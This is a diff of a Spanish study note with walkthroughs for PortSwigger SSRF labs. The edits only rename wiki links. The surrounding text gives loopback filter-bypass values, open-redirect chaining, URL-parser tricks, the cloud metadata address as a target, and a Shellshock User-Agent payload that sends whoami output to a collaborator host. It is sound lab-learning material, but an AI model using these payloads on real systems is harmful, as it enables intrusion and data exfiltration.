@@ -51,7 +51,7 @@ SSRF a localhost → a otro host interno → ciego (OOB) → bypass de lista neg
 ### Blind SSRF with out-of-band detection
 
 > [!example]- Solución
-> **Aísla:** SSRF ciego → [[SSRF - ciego fuera de banda]]
+> **Aísla:** SSRF ciego → [[SSRF - canal ciego]]
 >
 > 1. Acá el SSRF no está en `stockApi` sino en la cabecera `Referer`: el analytics del server **visita** esa URL en segundo plano, sin devolver nada.
 > 2. Sin salida visible, uso Collaborator como canal: si el server resuelve/visita mi dominio, hay SSRF.
@@ -63,7 +63,7 @@ SSRF a localhost → a otro host interno → ciego (OOB) → bypass de lista neg
 ### SSRF with blacklist-based input filter bypass
 
 > [!example]- Solución
-> **Aísla:** bypass de lista negra → [[SSRF - bypass de filtros]]
+> **Aísla:** bypass de lista negra → [[SSRF evasión - matriz de referencia]]
 >
 > 1. Mismo `stockApi`, pero un filtro bloquea `127.0.0.1` y `localhost` para frenar el acceso al admin local.
 > 2. Lista negra = enumera lo prohibido; esquivo con representaciones equivalentes del loopback. Pruebo `http://127.1`, `http://2130706433` (decimal), `http://[::1]`, o mezclo mayúsculas que la comparación no contempla.
@@ -76,7 +76,7 @@ SSRF a localhost → a otro host interno → ciego (OOB) → bypass de lista neg
 ### SSRF with filter bypass via open redirection
 
 > [!example]- Solución
-> **Aísla:** encadenar open redirect → [[SSRF - bypass de filtros]] + [[Open redirect]]
+> **Aísla:** encadenar open redirect → [[SSRF evasión - matriz de referencia]] + [[Open redirect]]
 >
 > 1. Ahora `stockApi` **solo** acepta URLs del propio host — no puedo poner una IP interna directa.
 > 2. Pero el propio sitio tiene un endpoint con **open redirect**: `/product/nextProduct?path=<url>` responde 302 hacia `path`.
@@ -89,7 +89,7 @@ SSRF a localhost → a otro host interno → ciego (OOB) → bypass de lista neg
 ### SSRF with whitelist-based input filter bypass
 
 > [!example]- Solución
-> **Aísla:** bypass de lista blanca → [[SSRF - bypass de filtros]]
+> **Aísla:** bypass de lista blanca → [[SSRF evasión - matriz de referencia]]
 >
 > 1. El filtro es lista blanca: solo acepta URLs cuyo host sea el dominio oficial. Hay que hacer que el **parser** crea que el host es el oficial pero resuelva a `localhost`.
 > 2. Abuso de la sintaxis de URL: `user@host` (credenciales embebidas) y `#` (fragmento). El parser toma como host lo que va tras `@`; si engaño dónde empieza el fragmento, el host efectivo cambia.
@@ -102,7 +102,7 @@ SSRF a localhost → a otro host interno → ciego (OOB) → bypass de lista neg
 ### Blind SSRF with Shellshock exploitation
 
 > [!warning] Pasos de memoria — verificar contra el lab (expert)
-> **Aísla:** SSRF ciego + Shellshock → [[SSRF - ciego fuera de banda]]
+> **Aísla:** SSRF ciego + Shellshock → [[SSRF - canal ciego]]
 >
 > 1. SSRF ciego vía `Referer` (como el lab OOB), apuntando a hosts internos que corren un CGI vulnerable a **Shellshock**.
 > 2. El payload Shellshock va en el `User-Agent` (lo que el CGI mete en una variable de entorno): `() { :; }; /usr/bin/nslookup $(whoami).BURP-COLLAB`.
@@ -113,8 +113,8 @@ SSRF a localhost → a otro host interno → ciego (OOB) → bypass de lista neg
 
 ## Qué me llevo
 
-- [ ] Validar → [[SSRF - ciego fuera de banda]] · [[SSRF - bypass de filtros]] (`probado:` → fecha, `contexto: portswigger-academy`)
-- [ ] Destinos internos típicos (metadata cloud 169.254.169.254) → [[SSRF - objetivos internos - matriz de referencia]]
+- [ ] Validar → [[SSRF - canal ciego]] · [[SSRF evasión - matriz de referencia]] (`probado:` → fecha, `contexto: portswigger-academy`)
+- [ ] Destinos internos típicos (metadata cloud 169.254.169.254) → [[SSRF destinos - matriz de referencia]]
 
 ## Notas
 
